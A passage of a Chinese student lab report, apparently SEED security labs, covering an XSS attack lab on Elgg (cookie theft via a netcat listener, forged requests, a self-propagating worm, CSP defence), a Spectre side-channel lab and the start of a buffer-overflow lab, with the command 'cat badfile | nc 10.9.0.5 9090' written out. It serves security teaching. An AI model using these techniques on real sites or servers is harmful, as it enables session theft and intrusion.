+<figure><img src="/assets/netsec/breach-072.jpg" alt="Vulnhub 实战靶场 Breach 1.0 实验截图" loading="lazy"></figure>
+<p>可以看到，我们成功得到了flag。</p>
+</section>
+<section id="lab-xss"><h2>五、XSS 攻击实验</h2>
+<h3 id="xss-task">1 作业题目</h3>
+<p>跨站点脚本（XSS）是一种常见于web 应用程序中的计算机安全漏洞。此漏洞使攻击者有可能将恶意代码（如JavaScripts）注入受害者的web 浏览器。</p>
+<p>为了演示攻击者可以做什么，我们在预先构建的Ubuntu VM 映像中设置了一个名为Elgg 的web 应用程序。我们已经注释掉了Elgg 的一些保护方法，故意使其容易受到XSS 攻击。学生们需要利用这些漏洞发动攻击，就像Samy Kamkar 在2005 年通过臭名昭著的Samy 蠕虫对MySpace 所做的那样。此攻击的最终目标是在用户之间传播XSS 蠕虫，这样无论谁查看受感染的用户配置文件都会受到感染，无论谁受感染都会将您（即攻击者）添加到他/她的好友列表中。</p>
+<h3 id="xss-steps">2 实验步骤及结果</h3>
+<p>实验准备：</p>
+<p>（1）在/etc/hosts 中添加下列条目，因为本实验用到的几个网站由容器10.9.0.5 托管，所以需要将网络服务器的名称映射到该IP 地址。</p>
+<figure><img src="/assets/netsec/xss-001.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>（2）进行启动：</p>
+<figure><img src="/assets/netsec/xss-002.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/xss-003.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/xss-004.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>可以看到，实验用到的服务和网站成功启动。</p>
+<h4>Task1: 发布恶意信息以显示警报窗口：</h4>
+<p>实验分析：该实验的目的是在Elgg 配置文件中嵌入JavaScript 程序，这样当其他用户查看你的配置文件时，JavaScript 程序会被执行并显示一个警报窗口。该实验的任务是利用XSS 攻击来显示一句恶意的话。</p>
+<p>（1）登录boby 账号，在它的profile 的Brief descriptions 中输入下面的弹窗提示代码：</p>
+<figure><img src="/assets/netsec/xss-005.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>（2）用boby 本人的账号进入主页即可看到弹窗：</p>
+<figure><img src="/assets/netsec/xss-006.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>（3）用其他人的账号（比如Alice）进入boby 的主页也会看到弹窗：</p>
+<figure><img src="/assets/netsec/xss-007.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>（4）不登录账号查看boby 的主页也能看到弹窗：</p>
+<figure><img src="/assets/netsec/xss-008.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<h4>Task2: 发布恶意信息以显示Cookie</h4>
+<p>实验分析：该实验的任务是利用XSS 攻击来显示访问的Cookies。</p>
+<p>（1）先登录boby 的账号，在其profile 的Brief descriptions 中换成以下的代码（能够显示访问的cookie）：</p>
+<figure><img src="/assets/netsec/xss-009.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>（2）使用boby 本人的账号，使用其他人的账号，不登录账号查看boby的主页都会显示其cookies 的值：</p>
+<figure><img src="/assets/netsec/xss-010.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>如上图，这是boby 访问自己的主页。</p>
+<figure><img src="/assets/netsec/xss-011.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>如上图，这是使用Alice 的账号访问boby 主页。</p>
+<figure><img src="/assets/netsec/xss-012.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>如上图，不登录账号访问boby 主页也会显示cookie。</p>
+<h4>Task3: 从受害者机器窃取Cookie</h4>
+<p>实验分析：上一个实验中编写的代码能够打印出用户的cookie,只有用户可以看到cookie,攻击者看不到，在本任务中，攻击者希望JavaScript 代码将cookie 发送给自己，所以，恶意JavaScript 代码需要向攻击者发送HTTP 请求，并在请求中附加Cookie.本实验的任务就是利用XSS 攻击来偷取受害者的Cookie.</p>
+<p>（1）对本机的5555 端口进行监听：</p>
+<figure><img src="/assets/netsec/xss-013.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>攻击者常用的程序是netcat，如果使用“-l”选项运行，它就会成为一个TCP 服务器，在指定端口上监听连接，该服务器程序基本上是将客户端发送的内容打印出来，并将运行服务器的用户输入的内容发送给客户端。</p>
+<p>（2）修改boby 账户中的Brief descriptions 的代码，使获得的cookie 值能发送到攻击者手上：</p>
+<figure><img src="/assets/netsec/xss-014.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>当JavaScript 插入img 标签时，浏览器会尝试从src 字段中的URL 加载图片，这样就会向攻击者的机器发送HTTP GET 请求，而上面的JavaScript 代码会将cookie1 发送到攻击者机器的5555 端口。</p>
+<p>（3）分别在登录boby 账号，登录Alice 账号，不登录账号时访问boby 主页，得到不同的监听结果：</p>
+<p>Boby:</p>
+<figure><img src="/assets/netsec/xss-015.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>Alice:</p>
+<figure><img src="/assets/netsec/xss-016.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>不登录账号：</p>
+<figure><img src="/assets/netsec/xss-017.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>上面是三种情况下得到的监听结果。</p>
+<h4>Task4: 成为受害者的朋友</h4>
+<p>实验分析：在这项任务中，需要编写一个恶意JavaScript 程序，在没有攻击者干预的情况下，直接从受害者的浏览器伪造HTTP 请求，攻击的目的是将Samy 添加为受害者的好友。</p>
+<p>（1）登录boby 账号来添加Samy 为好友，并进行抓包获取信息：</p>
+<figure><img src="/assets/netsec/xss-018.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/xss-019.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>由上面可以看出，通过查看好友信息，可以知道Samy 的id 为59。</p>
+<p>（2）结合题目提供的参考代码和抓取的请求信息，在boby 的profile 中的About me 部分写下如下的代码：</p>
+<figure><img src="/assets/netsec/xss-020.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>上述代码应该放在Samy 个人资料页面的About me 中，该字段提供两种编辑模式，编辑器模式和文本模式，编辑器模式会在输入的文本中添加额外的HTML 代码，而文本模式不会，我们不希望在攻击代码中添加任何额外代码，所以在输入代码之前，应该启用文本模式。</p>
+<p>（3）登录boby 账号，删除Samy 好友后，查看boby 的主页，可以看到成功添加Samy 为好友：</p>
+<figure><img src="/assets/netsec/xss-021.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>（4）登录Alice 账号,查看boby 的主页后，看到也成功添加了Samy 为好友：</p>
+<figure><img src="/assets/netsec/xss-022.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>Question1:脚本中的ts 和token 的作用：</p>
+<p>ts 和token 就是防御CSRF 攻击的秘密令牌，在请求时会被发送到服务端进行校验，校验通过请求才有效。这里在模拟发送添加好友请求自然也要在请求中附带这些令牌值。</p>
+<p>Question2:如果没有Edit HTML 模式，只能用普通的Editor Mode 还能攻击成功吗？</p>
+<p>不可以，因为它会在代码中添加各种标签并转义一些符号，比如下面这个例子，展示了变换前后的代码：</p>
+<figure><img src="/assets/netsec/xss-023.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/xss-024.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>而且我在刚开始的时候就没有设置为文本模式，而是使用了默认的编辑器模式，导致实验一直不成功，没法自动添加Samy 为好友。</p>
+<h4>Task5: 修改受害者个人资料</h4>
+<p>实验分析：这项任务的目的是在受害者访问Samy 的网页时修改受害者的个人资料，具体来说，就是修改About me 字段，与之前的任务类似，需要编写一个恶意JavaScript 程序，在没有攻击者干预的情况下，直接从受害者的浏览器伪造HTTP 请求。</p>
+<p>（1）首先在Samy 的主页修改一下About me 然后保存的同时使用HTTP Header Live 进行抓包，并找到包含About me 内容的部分：</p>
+<figure><img src="/assets/netsec/xss-025.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/xss-026.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>由上图可以看出，接口地址为http://www.seed-server.com/action/profile/edit，请求方式为POST.</p>
+<p>其中，在POST 请求中有一些重要字段：</p>
+<p>name:说明被修改的用户是谁description:说明修改about me：内容accesslevel:说明修改权限guid:修改人的编号</p>
+<p>（2）然后按照题目给出的示例代码和抓取到的信息在Samy 的About me部分写入下面的代码：</p>
+<figure><img src="/assets/netsec/xss-027.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>（3）然后登录Alice 的账号再次访问Samy 的主页后，发现Alice 的主页内容已经被篡改：</p>
+<figure><img src="/assets/netsec/xss-028.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/xss-029.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>Question3:为什么我们需要第➀行？删除这一行，然后重复你的攻击。</p>
+<p>报告并解释你的观察结果。</p>
+<p>答：因为如果移除了if 语句后，每当Samy 保存个人资料并返回个人资料页面时，原本用于攻击的JavaScript 代码就会被执行，导致About me 部分被修改，原有的攻击脚本也会随之消失，这样就没法继续对其他人进行攻击了，所以，必须保留if 条件判断，确保只有当目标用户的guid 与自己的不同时，才会执行修改操作。</p>
+<p>删除了if 语句，重新进行实验，发现登录Alice 账号再次访问Samy 主页时，Alice 的主页内容并没有被修改。</p>
+<h4>Task6: 编写一个自我传播的XSS 蠕虫</h4>
+<p>实验分析：本实验的任务是使用两种方法来实现自传播的XSS 攻击，第一种是Link Approach,即将脚本放在远端，在主页放入带src 属性的script 标签，这种方法简单，实现代码短；第二种是DOM Approach，即直接在主页放脚本，要处理修改的脚本和修改的内容功能一致的问题，相对比较复杂。</p>
+<p>方法一：Link Approach</p>
+<p>（1）先进行编写worm.js 蠕虫病毒：</p>
+<figure><img src="/assets/netsec/xss-030.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>（2）查看配置文件找到www.example60.com 的文件存储路径：</p>
+<figure><img src="/assets/netsec/xss-031.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>可以看到，在/var/www/csp 路径下。</p>
+<p>（3）将编写的蠕虫病毒worm.js 拷贝到该路径下：</p>
+<figure><img src="/assets/netsec/xss-032.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>（4）在Samy 的主页中使用src 属性链接到该蠕虫病毒：</p>
+<figure><img src="/assets/netsec/xss-033.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>（5）然后登录Alice 的账号进入Samy 主页后，发现自己的主页内容已经被篡改：</p>
+<figure><img src="/assets/netsec/xss-034.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>方法二：DOMApproach</p>
+<p>（1）这个方法不利用外部的js 文件，直接在网页上撰写功能相同的脚本，直接在Samy 的主页写入下面的代码并保存：</p>
+<figure><img src="/assets/netsec/xss-035.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>（2）首先是登录Alice 的账号访问Samy 的主页后发现主页内容被篡改，然后登录boby 的账号去访问Alice 的主页发现boby 的主页也被篡改，从而实现了传染功能：</p>
+<figure><img src="/assets/netsec/xss-036.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<h4>Task7: 使用内容安全策略防御XSS 攻击</h4>
+<p>1.描述并解释您访问这些网站时的观察结果：</p>
+<figure><img src="/assets/netsec/xss-037.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/xss-038.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/xss-039.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>由上图可以看出，32a 都是OK,32b 只有From self 和From www.example70.com 是OK，32c 只有Inline:Nonce(111-111-111)和From self 以及From www.example70.com 是OK。</p>
+<p>2.点击这三个网站网页中的按钮，描述并解释你的观察结果。</p>
+<figure><img src="/assets/netsec/xss-040.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/xss-041.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/xss-042.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>由上图可以看出，只有点击32a 的按钮会出现弹窗，而32b 和32c 都没有弹窗，因为在apache_csp.conf 配置文件中设置了内容安全策略，这些策略限制了可以执行脚本的来源。</p>
+<p>3. 在example32b 服务器上修改配置（调整Apache 配置），确保区域5 和6 显示正常。请将修改后的配置包含在实验报告中。</p>
+<p>（1）先查看配置文件，发现白名单中没有example60.com，所以要加上：</p>
+<figure><img src="/assets/netsec/xss-043.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/xss-044.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>如图所示，在/etc/apache2/sites-available 下的apache_csp.conf 中加上了*.example60.com。</p>
+<p>（2）然后重启apache2 服务，并刷新example32b.com，就可以看到完成要求：</p>
+<figure><img src="/assets/netsec/xss-045.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/xss-046.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>如图所示，已经完成5 和6 显示正常的要求。</p>
+<p>4. 修改example32c 服务器配置（调整PHP 代码），确保区域1、2、4、5、6 均显示为OK。请将修改后的配置包含在实验报告中。</p>
+<p>（1）查看配置文件phpindex.php 发现白名单中没有example60.com 和nonce-222-222-222，所以要加上：</p>
+<figure><img src="/assets/netsec/xss-047.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/xss-048.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>如图所示，在/var/www/csp 中修改phpindex.php 加上example60.com和nonce-222-222-222。</p>
+<p>（2）重启apache2 服务并刷新网页，即可完成要求：</p>
+<figure><img src="/assets/netsec/xss-049.jpg" alt="XSS 攻击实验 实验截图" loading="lazy"></figure>
+<p>如图所示，完成了1,2,4,5,6 显示OK 的要求。</p>
+<p>5. 请解释为什么内容安全策略（CSP）能帮助防范跨站脚本（XSS）攻击.</p>
+<p>答：因为内容安全策略（CSP）通过设定一系列的限制，对网页可以加载的资源类型和来源进行了严格的规定，这包括但不限于JavaScript 脚本、CSS样式表、图片等资源，以及它们可以被加载的URL。当一个网络应用实施了一套严格的CSP 策略后，即便是发现了XSS 漏洞的攻击者，也将面临无法迫使用户的浏览器执行其注入的恶意脚本的困境。所以，在通常情况下，CSP 仅允许执行那些附有正确nonce （一次性标识符）的脚本，而这个标识符是随机生成的，攻击者几乎不可能预测到正确的值，因此也就无法成功地将恶意脚本注入到用户的浏览器中执行。这种机制极大地增强了网页的安全性，防止了恶意脚本的执行，从而有效抵御了跨站脚本攻击。</p>
+</section>
+<section id="lab-spectre"><h2>六、幽灵攻击实验</h2>
+<h3 id="spectre-task">1 作业题目</h3>
+<p>幽灵攻击于2017 年发现，并于2018 年1 月公开披露，它利用关键漏洞进行攻击，存在于许多现代处理器中，包括Intel、AMD 和ARM处理器。漏洞允许程序突破进程间和进程内的隔离，以便恶意程序可以读取来自无法访问区域的数据。硬件保护不允许这样的访问机制（用于进程间的隔离）或软件保护机制（用于进程内的隔离），但CPU 设计中存在漏洞，可能会破坏保护。因为缺陷存在于硬件中，很难从根本上解决问题，除非更换CPU。幽灵和熔断漏洞代表了CPU 设计中的一种特殊类型的漏洞，它们还为安全教育提供了宝贵的一课。</p>
+<p>本实验的学习目标是让学生获得幽灵攻击的第一手经验。攻击本身非常复杂，因此我们将其分解为几个小步骤，每个步骤都是易于理解和执行。一旦学生理解了每一步，就不难理解了把所有的东西放在一起进行实际的攻击。本实验涵盖了以下内容:</p>
+<ul><li>幽灵攻击</li><li>侧通道攻击</li><li>CPU 缓存</li><li>CPU 微体系结构内的无序执行和分支预测</li></ul>
+<h3 id="spectre-steps">2 实验步骤及结果</h3>
+<h4>Task1: 从缓存读取与从内存读取：</h4>
+<p>实验分析：题目给出的代码通过测量访问不同数组元素的时间来利用时间侧信道。通过观察访问时间的差异，可以推断出某些数组元素是否在CPU 缓存中。这种差异可以被攻击者用于获取敏感信息，因为缓存中的数据访问时间明显更快。</p>
+<p>（1）代码分析：</p>
+<figure><img src="/assets/netsec/spectre-001.jpg" alt="幽灵攻击实验 实验截图" loading="lazy"></figure>
+<p>这段代码演示了侧信道攻击中的缓存侧信道信息。register uint64_t 表示将time1和time2 声明为64 位无符号整数类型，并使用register 关键字提示编译器将这些变量存储在寄存器中，以提高访问速度。volatile 关键字用于告诉编译器不要对该变量进行优化，以避免将变量的值缓存在寄存器或优化访问，而是直接从内存地址读取变量。在侧信道攻击中，我们需要对数组元素的读取操作保证实际的内存访问，因为在攻击中这个变量的值可能被别的进程改变，如果使用volatile 关键字就会导致编译器对该变量进行访问优化将其存储在寄存器中，这样攻击进程就无法准确获取到该变量的值。</p>
+<p>首先对array 写操作，将其存入cache，之后_mm_clflush(&amp;array[i * 4096]);使用_mm_clflush 函数刷新数组缓存，确保后续访问时需要从主内存中读取。array[3 * 4096] = 100;和array[7 * 4096] = 200;访问和修改数组中的一些元素。因此，包含这两个元素的页面将被缓存。</p>
+<p>（2）编译运行：</p>
+<figure><img src="/assets/netsec/spectre-002.jpg" alt="幽灵攻击实验 实验截图" loading="lazy"></figure>
+<p>可以看到，读取array[3*4096]和array[7*4096]时要比读取其他元素快得多。</p>
+<h4>Task2: 利用缓存作为侧信道</h4>
+<p>实验分析：利用侧信道攻击从受害者函数中提取一个作为索引的秘密值。假设有一个受害者函数，它使用一个秘密值作为索引从数组中加载一些值。同时假设无法从外部访问该秘密值。我们需要利用侧信道来获取这个秘密值。</p>
+<p>（1）代码分析：</p>
+<figure><img src="/assets/netsec/spectre-003.jpg" alt="幽灵攻击实验 实验截图" loading="lazy"></figure>
+<p>victim()函数是一个虚拟的受害者程序，它会访问一个敏感的内存位置（即secret*4096 + DELTA），并将其缓存到CPU 缓存中。</p>
+<figure><img src="/assets/netsec/spectre-004.jpg" alt="幽灵攻击实验 实验截图" loading="lazy"></figure>
+<p>reloadSideChannel()函数对数组进行遍历，每次访问一个数组元素的同时测量访问时间。如果访问时间小于给定的阈值（即CACHE_HIT_THRESHOLD），则可以认为该数组元素已经被缓存在CPU 缓存中，该数组元素的下标i 就是秘密信息secret。</p>
+<p>（2）进行编译运行：</p>
+<figure><img src="/assets/netsec/spectre-005.jpg" alt="幽灵攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/spectre-006.jpg" alt="幽灵攻击实验 实验截图" loading="lazy"></figure>
+<p>可以看到，如果是正常的实验成功，应该是只输出94 的结果，但现在所有的结果都输出了，之所以出现这种错误，很可能是因为系统/硬件层面的问题，而不是代码错误，因为CPU 缓存结构具有复杂性，现在CPU 有复杂的预取器，当访问array[i*4096+DELTA]时，每个地址相隔4KB，但硬件预取器可能识别出规律访问模式，预取到整个数组到缓存，导致大量测量都命中。</p>
+<h4>Task3: 乱序执行与分支预测</h4>
+<p>实验分析：乱序执行的目的是提高指令级并行度和整体性能。当某个指令的执行依赖于其他指令的结果时，传统的顺序执行可能会导致等待时间，浪费处理器的执行资源。而乱序执行可以在等待某个指令结果时，继续执行其他不依赖于该结果的指令，从而提高处理器的利用率和执行效率。乱序执行需要处理器具备复杂的硬件和逻辑支持。处理器需要准确地追踪指令之间的依赖关系，并通过重排序和数据预取等技术来实现乱序执行。这样可以最大程度地利用处理器的执行资源，提高指令的并行度，加快程序的执行速度。</p>
+<p>（1）代码分析：</p>
+<figure><img src="/assets/netsec/spectre-007.jpg" alt="幽灵攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/spectre-008.jpg" alt="幽灵攻击实验 实验截图" loading="lazy"></figure>
+<p>修改victim()函数为一个条件判断语句，对传入参数进行判断，小于10 则执行真分支，访问参数指向的元素（相当于放入缓存），否则不执行。</p>
+<figure><img src="/assets/netsec/spectre-009.jpg" alt="幽灵攻击实验 实验截图" loading="lazy"></figure>
+<p>在main()函数中，首先调用flushSideChannel()函数清空CPU 缓存，然后使用循环来训练CPU 执行victim()函数中的真分支，这样CPU 会将下一次分支执行的结果预测为true。</p>
+<p>（2）编译运行：</p>
+<figure><img src="/assets/netsec/spectre-010.jpg" alt="幽灵攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/spectre-011.jpg" alt="幽灵攻击实验 实验截图" loading="lazy"></figure>
+<p>可以看到，因为size=10,victim(97)中的if 条件为false，所以97 不应该出现在缓存命中列表中，而我们在结果中也没有看到97，说明是正确的，但是看到了许多其他的值，可能的原因是，现代CPU 的乱序执行窗口可能会推测性的预取更多数据，执行超出分支边界的更多指令，并且触发硬件预取器，而因为硬件预取器的激进行为，当访问模式是array[i*4096+DELTA]时，硬件预取器识别出跨度为4KB 的规律访问，可能访问了整个内存区域。</p>
+<h4>Task4: 幽灵攻击</h4>
+<p>实验分析：正如前一项任务中，即使条件判断为假，我们仍能让CPU 执行if 语句的真分支。若这种乱序执行未产生任何可见影响，则不会构成问题。然而，大多数具备此特性的处理器不会清理缓存，导致乱序执行的痕迹仍被留存。"幽灵"攻击正是利用这些残留痕迹窃取受保护机密——无论是其他进程的数据，还是同一进程内的数据。</p>
+<p>但是当涉及跨进程数据时，硬件层面的进程隔离机制会阻止进程间的数据窃取；而同一进程内的数据保护通常依赖沙盒机制等软件方案。"幽灵"攻击对两类机密均能奏效，但跨进程数据窃取远比同进程窃取困难。为简化实验流程，本实验仅聚焦于同进程内的数据窃取场景。</p>
+<p>（1）代码分析：</p>
+<figure><img src="/assets/netsec/spectre-012.jpg" alt="幽灵攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/spectre-013.jpg" alt="幽灵攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/spectre-014.jpg" alt="幽灵攻击实验 实验截图" loading="lazy"></figure>
+<p>在进行幽灵攻击时，首先训练CPU 执行真分支，即判断允许访问，这会导致CPU 下一次执行预测分支为真，然后再次清空CPU 缓存，然后使用超出沙盒范围的地址(index_beyond)访问秘密信息，由于进行判断用到的数据都不在缓存中，CPU 去取数据的同时，根据预测为真会先允许访问秘密信息，即使后面丢弃数据，秘密信息的值还是存在CPU 缓存中，最后用秘密信息作为索引访问映射的数组，放在CPU 缓存中的应该是数组中以秘密信息为下标对应的元素。最后调用reloadSideChannel()函数从CPU 缓存中读取秘密信息（访问时间最短的数组元素的下标）。</p>
+<p>（2）编译运行：</p>
+<figure><img src="/assets/netsec/spectre-015.jpg" alt="幽灵攻击实验 实验截图" loading="lazy"></figure>
+<p>之所以出现这种结果，是因为硬件方面的问题，首先是现代CPU 预取器可能预测了我们的访问模式，然后MESI/MOESI 协议在虚拟化环境中可能不同步，内存子系统也可能有问题，比如透明大页，启动时4KB 页面被合并成2MB 大页，在虚拟机环境中，也会有内存气球以及嵌套分页的问题，内存气球就是内存过度提交导致页面共享，嵌套分层是增加了内存访问延迟。</p>
+<h4>Task5: 提高攻击精度</h4>
+<p>实验分析：该实验是针对Task4 中攻击准确率较低做出了改进，从只进行一次攻击就得到结果，改进成重复进行1000 次攻击，根据这1000 次结果，取出概率最高的结果作为攻击结果。</p>
+<p>（1）代码分析：</p>
+<figure><img src="/assets/netsec/spectre-016.jpg" alt="幽灵攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/spectre-017.jpg" alt="幽灵攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/spectre-018.jpg" alt="幽灵攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/spectre-019.jpg" alt="幽灵攻击实验 实验截图" loading="lazy"></figure>
+<p>针对数组中映射的256 个元素，我们定义了一个大小为256 的数组score[]，score 的每一个值代表判断该下标是秘密信息的次数，确认次数越多表示这个下标是秘密信息的概率最大。最后取出score 值最大，即概率最高的内存块作为攻击结果。</p>
+<p>（3）编译运行：</p>
+<p>休眠10ms，命中989：</p>
+<figure><img src="/assets/netsec/spectre-020.jpg" alt="幽灵攻击实验 实验截图" loading="lazy"></figure>
+<p>休眠100ms,命中数995:</p>
+<figure><img src="/assets/netsec/spectre-021.jpg" alt="幽灵攻击实验 实验截图" loading="lazy"></figure>
+<h4>Task6: 窃取整个机密字符串</h4>
+<p>实验分析：该task 是在上一task 的基础上，在main 函数中加一个for 循环，每次使用buffer[index_beyond]读取的内存地址加一即可。</p>
+<p>（1）代码分析：</p>
+<figure><img src="/assets/netsec/spectre-022.jpg" alt="幽灵攻击实验 实验截图" loading="lazy"></figure>
+<p>（2）编译运行：</p>
+<figure><img src="/assets/netsec/spectre-023.jpg" alt="幽灵攻击实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/spectre-024.jpg" alt="幽灵攻击实验 实验截图" loading="lazy"></figure>
+<p>可以看到实验失败，之所以出现这种情况，可能的原因有，系统层面的干扰，当CPU看到访问模式array[i*4096+DELTA]时，预取器会识别规律，并预取了多个相邻的缓存行，其中就包括array[5]。</p>
+</section>
+<section id="lab-bof"><h2>七、缓冲区溢出实验</h2>
+<h3 id="bof-task">1 作业题目</h3>
+<p>本实验的学习目标是让学生将从课堂上学到的有关缓冲区溢出漏洞的知识进行实践，从而获得有关该漏洞的第一手经验。缓冲区溢出是指程序试图将数据写入预先分配的固定长度缓冲区边界之外的情况。恶意用户可利用此漏洞改变程序的流控制，甚至执行任意代码。</p>
+<p>此漏洞是由于数据存储（如缓冲区）和控件存储（如返回地址）的混合造成的：数据部分的溢出会影响程序的控制流，因为溢出会改变返回地址。</p>
+<p>本实验将提供四台不同的服务器，每台服务器运行一个带有缓冲区溢出漏洞的程序。实验任务是开发一个利用漏洞的程序，并最终获得这些服务器上的root 权限。除了进行这些攻击实验之外，还将试验几种针对缓冲区溢出攻击的对策。学生需要评估这些计划是否有效，并解释原因。</p>
+<h3 id="bof-steps">2 实验步骤及结果</h3>
+<h4>准备工作：</h4>
+<p>（1）进入Labsetup 文件夹，使用命令开启docker:</p>
+<figure><img src="/assets/netsec/bof-001.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/bof-002.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>可以看到已经成功与服务器连接。</p>
+<p>（2）关闭防火墙和ALSR（地址空间随机化）：</p>
+<figure><img src="/assets/netsec/bof-003.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<h4>Task1: 熟悉shellcode：</h4>
+<p>（1）先运行shellcode_32.py 和shellcode_64.py 两个文件，得到codefile_32和codefile_64 两个输出文件：</p>
+<figure><img src="/assets/netsec/bof-004.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>（2）使用make 进行编译call_shellcode.c：</p>
+<figure><img src="/assets/netsec/bof-005.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>可以看到，编译成功。</p>
+<p>（3）测试一下两个输出文件：</p>
+<figure><img src="/assets/netsec/bof-006.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/bof-007.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>可以看到，两个输出文件正常。</p>
+<p>（4）然后先创建一个要求被删除的文件target_file.txt:</p>
+<figure><img src="/assets/netsec/bof-008.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>（5）修改shellcode_32.py 文件中的shellcode 变量，为了保证shellcode 的字符数量相同，所以使用空格填充对齐：</p>
+<figure><img src="/assets/netsec/bof-009.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>（6）先用make clean 清理一下，然后重新执行shellcode_32.py，再进行make,重新执行a32.out 输出文件：</p>
+<figure><img src="/assets/netsec/bof-010.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>发现target_file.txt 文件被成功删除。</p>
+<h4>Task2: Level-1 Attack:</h4>
+<p>（1）先测试目标服务器和端口是否正确连通：</p>
+<figure><img src="/assets/netsec/bof-011.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/bof-012.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>可以看到是正常连通的。</p>
+<p>（2）得到ebp=0xffffd2a8，buffer address=0xffffd238，进行修改exploit.py文件：</p>
+<figure><img src="/assets/netsec/bof-013.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/bof-014.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>修改start 的值为517-len（shellcode）</p>
+<figure><img src="/assets/netsec/bof-015.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>修改ret 的值为ebp+4，offset 的值为ebp-buffer address+4。</p>
+<p>（3）执行exploit.py 文件，并执行cat badfile | nc 10.9.0.5 9090 语句，在server中可以得到返回：</p>
+<figure><img src="/assets/netsec/bof-016.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<figure><img src="/assets/netsec/bof-017.jpg" alt="缓冲区溢出实验 实验截图" loading="lazy"></figure>
+<p>可以看到成功得到success.</p>
